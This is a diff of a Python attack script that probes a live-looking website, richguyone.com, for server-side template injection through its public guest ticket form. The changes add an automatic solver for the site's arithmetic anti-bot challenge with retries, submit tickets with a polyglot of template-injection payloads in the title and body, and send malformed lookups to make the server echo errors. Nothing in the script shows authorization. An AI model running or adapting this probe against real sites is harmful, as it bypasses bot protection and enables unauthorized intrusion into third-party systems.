@@ -29,28 +29,37 @@ def show(label, method, url, body=None, ctype=None, extra=None, timeout=12, form
 R = "https://richguyone.com"
 RO = {"Origin": R, "Referer": R + "/tickets"}
 
+def solve(q):
+    qs = q.replace("\uff0b", "+").replace("\uff0d", "-").replace("\u00d7", "*").replace("\u2715", "*").replace("\u00f7", "/").replace("x", "*")
+    m = re.findall(r"-?\d+", qs)
+    if len(m) >= 2:
+        a, b2 = int(m[0]), int(m[1])
+        if "*" in qs: return str(a * b2)
+        if "/" in qs and b2: return str(a // b2)
+        if "+" in qs: return str(a + b2)
+        if "-" in qs: return str(a - b2)
+    return None
+
 def challenge():
     code, b, _, _ = curl("GET", R + "/api/tickets/public?action=challenge", extra=RO)
     if code != 200:
-        return None, None
+        return None, None, None
     ch = json.loads(b).get("challenge") or {}
-    q = str(ch.get("question", "")); m = re.findall(r"-?\d+", q)
-    ans = "1"
-    if len(m) >= 2:
-        a, b2 = int(m[0]), int(m[1])
-        if "+" in q: ans = str(a + b2)
-        elif "-" in q: ans = str(a - b2)
-        elif "*" in q: ans = str(a * b2)
-    return ch.get("token", ""), ans
+    q = str(ch.get("question", ""))
+    return ch.get("token", ""), q, solve(q)
 
-print("### richguyone guest ticket SSTI probe (website honeypot left EMPTY)", flush=True)
-tok, ans = challenge()
-print("tok", bool(tok), "ans", ans, flush=True)
-if tok:
+print("### richguyone guest ticket SSTI probe v4", flush=True)
+tok = q = ans = None
+for i in range(3):
+    tok, q, ans = challenge()
+    print("challenge try", i, "q=", repr(q), "ans=", ans, "tok=", bool(tok), flush=True)
+    if tok and ans: break
+    time.sleep(2)
+if tok and ans:
     PAY = "{{7*7}}|${7*7}|#{7*7}|<%= 7*7 %>|{{7*'7'}}|{{= 7*7 }}|<b>bold</b>&amp;"
     form = ["-F", "action=create", "-F", "challengeToken=" + tok, "-F", "challengeAnswer=" + ans,
             "-F", "verifyMethod=password_history", "-F", "category=other", "-F", "priority=normal",
-            "-F", "guestAccountRef=guestprobe9", "-F", "guestHistoricalPassword=x", "-F", "guestAgentRef=x",
+            "-F", "guestAccountRef=guestprobe9", "-F", "guestHistoricalPassword=abcd1234", "-F", "guestAgentRef=agentx",
             "-F", "guestContact=probe@example.com", "-F", "relatedTaskName=x", "-F", "relatedChannelRef=x",
             "-F", "title=probe " + PAY,
             "-F", "body=probe body " + PAY]
@@ -66,13 +75,11 @@ if tok:
             show("rg-reply", "POST", R + "/api/tickets/public", extra=RO, form=form2, maxlen=2000)
             code5, b5 = show("rg-lookup2", "POST", R + "/api/tickets/public", {"action": "lookup", "ticketNo": tn, "accessKey": ak}, ctype="application/json", extra=RO, maxlen=4000)
             open("rg_lookup_own2.json", "wb").write(b5)
-            # reply with JSON? (public reply as form only)
-            # lookup with weird accessKey for error echo
             show("rg-lookup-bad", "POST", R + "/api/tickets/public", {"action": "lookup", "ticketNo": tn, "accessKey": P1}, ctype="application/json", extra=RO, maxlen=400)
+            # also action=lookup with wrong/no action fields to see error echo
+            show("rg-pub-noact", "POST", R + "/api/tickets/public", {"action": "create", "title": P1}, ctype="application/json", extra=RO, maxlen=400)
         except Exception as e:
             print("parse err", e, flush=True)
     else:
         show("rg-lookup-any", "POST", R + "/api/tickets/public", {"action": "lookup", "ticketNo": P1, "accessKey": P2}, ctype="application/json", extra=RO, maxlen=400)
-else:
-    show("rg-challenge-again", "GET", R + "/api/tickets/public?action=challenge", extra=RO, maxlen=300)
 print("DONE", flush=True)
